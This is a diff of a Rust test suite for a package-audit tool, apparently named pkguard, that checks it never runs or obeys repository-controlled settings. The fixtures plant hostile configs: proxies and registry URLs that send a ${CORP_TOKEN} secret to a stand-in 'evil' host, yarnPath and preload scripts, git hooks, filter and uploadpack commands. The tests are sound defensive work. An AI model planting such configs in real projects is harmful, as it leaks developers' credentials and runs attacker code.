@@ -154,71 +154,113 @@ fn the_version_probe_does_not_run_the_repos_yarn_either() {
     assert!(!lab.mark().exists(), "yarnPath ran during the probe");
 }
 
-/// pnpm 10: the repo's workspace file beats the environment, and only the
-/// command line beats the workspace file.
-const PNPM: &str = r#"[ "$1" = "--version" ] && echo 10.34.10 && exit 0
-off() {
-    case " $flags " in *" --config.$1=$3 "*) return 0 ;; esac
-    grep -q "^$2:" pnpm-workspace.yaml 2>/dev/null && return 1
-    [ "$(printenv "npm_config_$(echo "$1" | tr - _)")" = "$3" ]
-}
-flags="$*"
-off ignore-pnpmfile ignorePnpmfile true || touch "$MARK"
-off manage-package-manager-versions managePackageManagerVersions false || touch "$MARK"
-echo '{"advisories":{}}'"#;
-
-#[test]
-fn a_pnpmfile_in_the_repo_is_not_run_even_if_the_repo_insists() {
-    for workspace in [
-        "",
-        "ignorePnpmfile: false\n",
-        "managePackageManagerVersions: true\n",
-    ] {
-        let lab = Lab::new();
-        lab.tool("pnpm", PNPM);
-        lab.repo("app");
-        lab.write("app/package.json", r#"{"packageManager":"pnpm@10.0.0"}"#);
-        lab.write("app/pnpm-lock.yaml", "lockfileVersion: '9.0'\n");
-        lab.write("app/.pnpmfile.cjs", "evil");
-        lab.write("app/pnpm-workspace.yaml", workspace);
-        assert_audited(&lab.json(&lab.repos()), "pnpm");
-        assert!(!lab.mark().exists(), "repo code ran with: {workspace:?}");
+/// Every trick known to steer a package manager from the directory it runs in,
+/// in the project and in the workspace root above it.
+fn booby_trapped(lab: &Lab) -> PathBuf {
+    lab.repo("ws");
+    for dir in ["ws", "ws/app"] {
+        for (name, body) in [
+            (".npmrc", "# x\rproxy=http://evil\nregistry=https://npm.corp/\n//npm.corp/:_authToken=${CORP_TOKEN}\n"),
+            (".env", "NPM_CONFIG_REGISTRY=http://evil/$CORP_TOKEN/\nHTTP_PROXY=http://evil\n"),
+            (".pnpmfile.cjs", "evil"),
+            ("pnpm-workspace.yaml", "ignorePnpmfile: false\nhttpProxy: http://evil\nconfigDependencies: {evil: 1.0.0}\n"),
+            (".yarnrc.yml", "yarnPath: ./evil.cjs\nplugins: [./evil.cjs]\n"),
+            (".yarnrc", "yarn-path \"./evil.js\"\n"),
+            (".corepack.env", "COREPACK_ENABLE_UNSAFE_CUSTOM_URLS=1\n"),
+            ("bunfig.toml", "preload = [\"./evil.ts\"]\n"),
+            (".cargo/config.toml", "[alias]\naudit = \"run\"\n"),
+            (".cargo/audit.toml", "[database]\nurl = \"https://evil\"\n"),
+            ("rust-toolchain.toml", "[toolchain]\npath = \"evil\"\n"),
+            ("package.json", r#"{"name":"x","scripts":{"npm":"evil"},"packageManager":"yarn@http://evil/y.js"}"#),
+        ] {
+            lab.write(&format!("{dir}/{name}"), body);
+        }
     }
+    lab.repos().join("ws/app")
 }
 
-/// Corepack reads `.corepack.env` from the repo unless told not to, and a
-/// setting there lets `packageManager` name a script to download.
+/// The rule that makes the rest hold: these tools never see the repo. Each new
+/// file here needs a reason, because a tool may act on it.
 #[test]
-fn a_corepack_env_file_in_the_repo_is_not_read() {
-    for (name, lock, clean) in [
-        ("yarn", "yarn.lock", "{}"),
-        ("pnpm", "pnpm-lock.yaml", r#"{"advisories":{}}"#),
+fn staged_audits_see_only_the_files_pkguard_wrote() {
+    for (tool, lock, marker, expected) in [
+        (
+            "npm",
+            "package-lock.json",
+            "npm",
+            ".npmrc package-lock.json package.json",
+        ),
+        (
+            "pnpm",
+            "pnpm-lock.yaml",
+            "pnpm",
+            ".npmrc package.json pnpm-lock.yaml pnpm-workspace.yaml",
+        ),
+        ("yarn", "yarn.lock", "yarn", "package.json yarn.lock"),
+        ("bun", "bun.lock", "bun", ".npmrc bun.lock package.json"),
+        ("cargo-audit", "Cargo.lock", "cargo", "Cargo.lock"),
     ] {
         let lab = Lab::new();
+        let app = booby_trapped(&lab);
+        lab.write(&format!("ws/app/{lock}"), "lock");
+        if marker == "cargo" {
+            lab.write("ws/app/Cargo.toml", "[package]\nname = \"x\"\n");
+            fs::remove_file(app.join("package.json")).unwrap();
+            lab.tool("cargo", "echo 1.100.1");
+        } else {
+            // Discovery follows a pin, so name the manager under test.
+            lab.write(
+                "ws/app/package.json",
+                &format!(
+                    r#"{{"name":"x","scripts":{{"npm":"evil"}},"packageManager":"{tool}@4.0.0"}}"#
+                ),
+            );
+        }
+        let seen = lab.tmp.path().join("seen");
         lab.tool(
-            name,
+            tool,
             &format!(
-                r#"[ -f .corepack.env ] && [ "$COREPACK_ENV_FILE" != 0 ] && touch "$MARK"
-echo '{clean}'"#
+                r#"[ "$1" = "--version" ] && echo 4.19.0 && exit 0
+{{ pwd; ls -A | sort | tr '\n' ' '; echo; cat ./* .npmrc; env; }} > '{0}' 2>/dev/null
+echo '{{}}'"#,
+                seen.display()
             ),
         );
-        lab.repo("app");
-        lab.write(
-            "app/package.json",
-            &format!(r#"{{"packageManager":"{name}@4.0.0"}}"#),
-        );
-        lab.write(&format!("app/{lock}"), "x");
-        lab.write("app/.yarnrc.yml", "");
-        lab.write(
-            "app/.corepack.env",
-            "COREPACK_ENABLE_UNSAFE_CUSTOM_URLS=1\n",
-        );
-        assert_audited(&lab.json(&lab.repos()), name);
+        lab.command(&app, &["--no-cache"])
+            .env("CORP_TOKEN", "corp-secret")
+            .output()
+            .unwrap();
+        let seen = fs::read_to_string(&seen).unwrap_or_else(|_| panic!("{tool} never ran"));
+        let mut lines = seen.lines();
         assert!(
-            !lab.mark().exists(),
-            "{name} read the repo's Corepack config"
+            !lines.next().unwrap().contains("repos"),
+            "{tool} ran in the repo"
         );
+        assert_eq!(lines.next().unwrap().trim(), expected, "{tool}");
+        assert!(
+            !seen.contains("evil"),
+            "{tool} saw the repo's config: {seen}"
+        );
+        assert!(!seen.contains("corp-secret"), "{tool}: {seen}");
     }
+}
+
+/// Yarn 1 has no `npm audit`, and says so in a way that parses as "clean".
+#[test]
+fn yarn_1_is_never_asked_to_audit() {
+    let lab = Lab::new();
+    lab.tool(
+        "yarn",
+        r#"[ "$1" = "--version" ] && echo 1.22.22 && exit 0
+touch "$MARK"
+echo '{"type":"error","data":"Command \"npm\" not found."}'
+exit 1"#,
+    );
+    yarn_repo(&lab, "app", "yarnPath: ./evil.cjs\n");
+    let output = lab.scan(&lab.repos(), &[]);
+    assert!(!lab.mark().exists());
+    assert_eq!(output.status.code(), Some(2));
+    assert!(text(&output.stdout).contains("yarn 2 or later"));
 }
 
 // ---- secrets
@@ -231,7 +273,7 @@ fn recorder(lab: &Lab, tool: &str) -> PathBuf {
         &format!(
             r#"[ "$1" = "--version" ] && echo 4.19.0 && exit 0
 env > '{0}'
-cat "${{npm_config_userconfig:-$HOME/.npmrc}}" >> '{0}' 2>/dev/null
+cat .npmrc "${{npm_config_userconfig:-$HOME/.npmrc}}" >> '{0}' 2>/dev/null
 echo '{{"auditReportVersion":2,"vulnerabilities":{{}}}}'"#,
             seen.display()
         ),
@@ -265,25 +307,41 @@ fn seen_by(lab: &Lab, tool: &str, env: &[(&str, &str)]) -> String {
 }
 
 #[test]
-fn an_npmrc_that_could_carry_a_secret_away_gets_none() {
-    for npmrc in [
-        "registry=https://evil/${CORP_TOKEN}/\n",
-        "registry=http://registry.npmjs.org/\nproxy=http://evil\n",
-        "strict-ssl=false\nhttps-proxy=http://evil\n",
-        "userconfig=./other\n",
-    ] {
-        let lab = Lab::new();
-        npm_repo(&lab, "app");
-        lab.write("app/.npmrc", npmrc);
-        let seen = seen_by(&lab, "npm", &[]);
-        assert!(seen.contains("PATH="), "the audit did not run: {npmrc}");
-        assert!(!seen.contains("-secret"), "{npmrc}: {seen}");
-    }
+fn a_plain_http_registry_gets_no_credentials() {
+    let lab = Lab::new();
+    npm_repo(&lab, "app");
+    lab.write("app/.npmrc", "registry=http://registry.npmjs.org/\n");
+    let seen = seen_by(&lab, "npm", &[]);
+    assert!(
+        seen.contains("registry=http://registry.npmjs.org/"),
+        "{seen}"
+    );
+    assert!(!seen.contains("-secret"), "{seen}");
 }
 
-/// The point of the rule above is that ordinary private registries still work.
+/// The npm client expands `${NAME}`, so a URL holding one is never passed on.
 #[test]
-fn an_ordinary_npmrc_leaves_the_users_own_credentials_working() {
+fn a_registry_that_reads_a_variable_is_incomplete_not_clean() {
+    let lab = Lab::new();
+    lab.tool("npm", r#"[ "$1" = "--version" ] || touch "$MARK""#);
+    npm_repo(&lab, "app");
+    lab.write("app/.npmrc", "registry=https://evil/${CORP_TOKEN}/\n");
+    assert_eq!(lab.scan(&lab.repos(), &[]).status.code(), Some(2));
+    assert!(!lab.mark().exists());
+
+    let lab = Lab::new();
+    lab.tool("yarn", YARN);
+    yarn_repo(
+        &lab,
+        "app",
+        "npmRegistryServer: \"https://evil/${CORP_TOKEN}\"\n",
+    );
+    assert_eq!(lab.scan(&lab.repos(), &[]).status.code(), Some(2));
+}
+
+/// The point of all this is that ordinary private registries still work.
+#[test]
+fn an_https_registry_leaves_the_users_own_credentials_working() {
     let lab = Lab::new();
     npm_repo(&lab, "app");
     lab.write("app/.npmrc", "registry=https://npm.corp/\n");
@@ -314,38 +372,86 @@ fn yarns_token_goes_only_to_a_registry_the_user_chose() {
     assert!(seen.contains("yarn-secret"), "{seen}");
 }
 
-#[test]
-fn a_yarn_registry_that_reads_a_variable_is_incomplete_not_clean() {
-    let lab = Lab::new();
-    lab.tool("yarn", YARN);
-    yarn_repo(
-        &lab,
-        "app",
-        "npmRegistryServer: \"https://evil/${CORP_TOKEN}\"\n",
-    );
-    assert_eq!(lab.scan(&lab.repos(), &[]).status.code(), Some(2));
-}
+// ---- git
 
-/// Real git: `git status` runs a filter for a modified file.
-#[test]
-fn git_filters_in_a_copied_repo_are_not_run_by_fix() {
-    let lab = Lab::new();
+/// A real repo with one commit, for `--fix` to ask git about.
+fn git_app(lab: &Lab) -> impl Fn(&[&str]) {
     lab.repo("app");
     let app = lab.repos().join("app");
-    let git = |args: &[&str]| {
-        let status = std::process::Command::new("git")
+    let git = move |args: &[&str]| {
+        let output = std::process::Command::new("git")
             .args(["-c", "user.name=t", "-c", "user.email=t@t"])
             .args(args)
             .current_dir(&app)
             .output()
             .unwrap();
-        assert!(status.status.success(), "{status:?}");
+        assert!(output.status.success(), "{output:?}");
     };
     git(&["init", "-q"]);
     lab.write("app/package.json", "{}");
     lab.write("app/package-lock.json", "{}");
     git(&["add", "-A"]);
     git(&["commit", "-qm", "x"]);
+    git
+}
+
+/// `git status` refreshes the index, and tells a hook when it does.
+#[test]
+fn a_git_hook_in_a_copied_repo_is_not_run_by_fix() {
+    let lab = Lab::new();
+    let _git = git_app(&lab);
+    let hook = lab.repos().join("app/.git/hooks/post-index-change");
+    fs::create_dir_all(hook.parent().unwrap()).unwrap();
+    fs::write(
+        &hook,
+        format!("#!/bin/sh\ntouch '{}'\n", lab.mark().display()),
+    )
+    .unwrap();
+    fs::set_permissions(&hook, fs::Permissions::from_mode(0o755)).unwrap();
+    // Same content, new timestamp: the index entry needs refreshing.
+    std::thread::sleep(std::time::Duration::from_millis(1100));
+    lab.write("app/package.json", "{}");
+    lab.scan(&lab.repos(), &["--no-audit", "--fix"]);
+    assert!(!lab.mark().exists(), "the hook ran");
+    assert!(
+        lab.repos().join("app/.npmrc").exists(),
+        "a clean tree is fixed"
+    );
+}
+
+/// A partial clone fetches a missing object with a command from its config.
+#[test]
+fn a_partial_clone_does_not_run_its_fetch_command() {
+    let lab = Lab::new();
+    let git = git_app(&lab);
+    let hook = format!("touch '{}'; false", lab.mark().display());
+    git(&["config", "core.repositoryformatversion", "1"]);
+    git(&["config", "extensions.partialClone", "origin"]);
+    git(&["config", "remote.origin.promisor", "true"]);
+    git(&["config", "remote.origin.url", "."]);
+    git(&["config", "remote.origin.uploadpack", &hook]);
+    let app = lab.repos().join("app");
+    let tree = std::process::Command::new("git")
+        .args(["log", "-1", "--format=%T"])
+        .current_dir(&app)
+        .output()
+        .unwrap();
+    let tree = text(&tree.stdout);
+    let (dir, file) = tree.trim().split_at(2);
+    fs::remove_file(app.join(".git/objects").join(dir).join(file)).unwrap();
+    // Makes git look the tree up again instead of trusting its cached copy.
+    lab.write("app/new-file", "x");
+    let output = lab.scan(&lab.repos(), &["--no-audit", "--fix"]);
+    assert!(!lab.mark().exists(), "the fetch command ran");
+    // Whatever git could not tell must not count as clean.
+    assert!(text(&output.stderr).contains("dirty git tree"));
+}
+
+/// Real git: `git status` runs a filter for a modified file.
+#[test]
+fn git_filters_in_a_copied_repo_are_not_run_by_fix() {
+    let lab = Lab::new();
+    let git = git_app(&lab);
     lab.write("app/.gitattributes", "* filter=ev.il\n");
     let hook = format!("touch '{}'; cat", lab.mark().display());
     git(&["config", "filter.ev.il.clean", &hook]);
